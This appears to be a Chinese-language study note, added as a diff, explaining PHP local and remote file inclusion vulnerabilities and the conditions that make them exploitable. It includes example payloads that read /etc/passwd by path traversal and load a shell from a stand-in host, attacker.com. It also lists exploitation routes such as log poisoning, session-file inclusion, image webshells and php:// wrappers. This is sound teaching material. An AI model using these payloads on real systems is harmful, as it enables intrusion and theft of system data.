@@ -1,0 +1,24 @@
+文件包含漏洞的根源在于：当这些函数的文件路径参数可以由用户（攻击者）控制，并且服务端没有进行严格的校验或校验可被绕过时，攻击者就能让服务器加载并执行一个非预期的、甚至是恶意的文件。这本质上是一种“注入”型漏洞，通过输入可控的脚本或代码，让服务器端执行。
+1. 本地文件包含 (Local File Inclusion, LFI)
+定义：包含的文件位于服务器本地。
+利用方式：攻击者需要利用目录遍历（如 ../）来访问服务器上的其他文件。
+典型Payload：?file=../../../../etc/passwd（读取系统账户文件）。
+2. 远程文件包含 (Remote File Inclusion, RFI)
+定义：包含的文件位于远程服务器（攻击者控制的服务器）上。
+利用方式：直接让目标服务器加载并执行一个外部URL指向的恶意文件。
+典型Payload：?file=http://attacker.com/shell.txt。
+关键前提：RFI的利用高度依赖PHP配置。必须在 php.ini 中同时开启以下两个选项：
+allow_url_fopen = On：允许将URL作为文件打开。
+allow_url_include = On：（默认关闭） 允许 include/require 函数包含URL。
+
+触发条件
+1、include、require 等包含函数，并且其文件路径参数直接或间接地来自用户输入（如 $_GET['file']），且没有进行充分的安全校验
+2、服务器的PHP配置没有禁用危险的包含函数或伪协议。如果 disable_functions 中包含 include，或 allow_url_include、相关伪协议被禁用，利用方式会受限。
+3、文件层面：存在可被包含的恶意内容载体。通过其他手段（如文件上传、日志注入、Session注入）在服务器上“投放”一个内容可控的文件。
+
+LFI
+读取敏感文件	直接包含 /etc/passwd、配置文件等，获取信息。	知道目标文件的路径。
+配合文件上传 (图片马)	上传一个包含PHP代码的图片文件，然后用LFI包含它来执行代码。	存在文件上传点，且知道上传文件的路径。
+包含日志文件 (Log Poisoning)	将PHP代码注入到Web服务器的日志（如 access.log）中，然后LFI包含该日志文件来执行代码。	知道日志文件的路径，且日志内容部分可控（如User-Agent头）。
+包含Session文件	将恶意代码写入Session文件（通过可控的Session变量），然后LFI包含对应的Session文件。	需要知道Session文件的存储路径（可从 phpinfo() 获取）和Session ID。
+利用PHP伪协议	使用 php://filter、php://input、data:// 等内置协议，实现文件读取或代码执行，无需在服务器上预先放置文件。	相关伪协议未被禁用。php://filter 常用于读取源码。
